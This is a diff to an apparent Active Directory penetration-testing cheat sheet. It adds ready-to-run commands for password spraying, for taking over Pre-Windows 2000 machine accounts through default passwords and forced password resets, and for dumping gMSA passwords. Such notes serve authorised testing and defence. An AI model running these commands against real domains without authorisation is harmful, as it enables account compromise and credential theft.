@@ -151,6 +151,9 @@ Get-ForestTrust
 # crackmapexec
 cme smb <dc_ip> -u user -p pass --pass-pol
 
+# enum4linux-ng
+enum4linux-ng -P -u <user> -p <pass> <dc_ip>
+
 # net command (from Windows)
 net accounts /domain
 
@@ -169,6 +172,29 @@ ldapsearch -h <dc_ip> -x -b "DC=domain,DC=local" -s sub "*" | grep -m 1 -B 10 pw
 ```
 
 Rule: if LockoutBadCount = 5, spray maximum 3 passwords and wait LockoutDuration before next batch.
+
+---
+
+## Password spraying
+
+Test one password across many accounts. Respects lockout — always check policy first.
+
+```bash
+# crackmapexec spray (SMB)
+crackmapexec smb <dc_ip> -u users.txt -p 'Password2024!' --continue-on-success
+
+# kerbrute spray (Kerberos — lower noise than SMB)
+kerbrute passwordspray -d domain.local --dc <dc_ip> users.txt 'Password2024!'
+
+# DomainPasswordSpray.ps1 (from domain-joined Windows — auto-enumerates users)
+Import-Module .\DomainPasswordSpray.ps1
+Invoke-DomainPasswordSpray -Password 'Welcome1' -OutFile spray_success -ErrorAction SilentlyContinue
+
+# trevorspray — LDAP spray (staggered, lockout-aware)
+trevorspray -u users.txt -p 'Password2024!' --host <dc_ip> --lockout-threshold 3
+```
+
+See `offensive-tools/windows/kerbrute/`, `offensive-tools/windows/trevorspray/`.
 
 ---
 
@@ -309,6 +335,31 @@ crackmapexec smb <dc_ip> -u user -p pass -M gpp_password
 
 ---
 
+## Pre-Windows 2000 machine account exploitation
+
+Machine accounts in the "Pre-Windows 2000 Compatible Access" group have default passwords set to lowercase machine name (without trailing `$`). If the machine was never domain-joined or its password never rotated, the default still works.
+
+```bash
+# Identify Pre-2000 members
+nxc ldap <dc_ip> -u user -p pass -d domain.local -M groupmembership -o USER='Pre-Windows 2000 Compatible Access'
+# Or via LDAP:
+ldapsearch -x -H ldap://<dc_ip> -D "user@domain.local" -w pass -b "DC=domain,DC=local" \
+  "(&(objectClass=computer)(memberOf=CN=Pre-Windows 2000 Compatible Access,CN=Builtin,DC=domain,DC=local))" sAMAccountName userAccountControl
+
+# Test default password (machine "SRV01$" → password "srv01")
+nxc smb <dc_ip> -u 'SRV01$' -p 'srv01' -d domain.local
+
+# Change to controlled password via RPC-SAMR (requires valid domain user context)
+net rpc password 'SRV01$' 'NewPass123!' -U 'domain.local/user%pass' -S <dc_ip>
+
+# Or via impacket changepasswd
+impacket-changepasswd domain.local/'SRV01$':'srv01'@<dc_ip> -newpass 'NewPass123!'
+```
+
+**Impact**: machine accounts often have group memberships granting gMSA read, local admin on other hosts, or constrained delegation. Check `memberOf` immediately after takeover.
+
+---
+
 ## UAC enumeration
 
 ```powershell
@@ -373,6 +424,9 @@ python3 gMSADumper.py -u user -p pass -d domain.local -l <dc_ip>
 
 # nxc module
 nxc ldap <dc_ip> -u user -p pass -M gmsa
+
+# gMSA with machine account (common: Domain Secure Servers / Domain Controllers can read gMSA)
+nxc ldap <dc_ip> -u 'SRV01$' -p 'NewPass123!' -d domain.local --gmsa
 
 # From Windows (PowerShell AD module)
 $gmsa = Get-ADServiceAccount -Identity svc_gmsa -Properties msDS-ManagedPassword
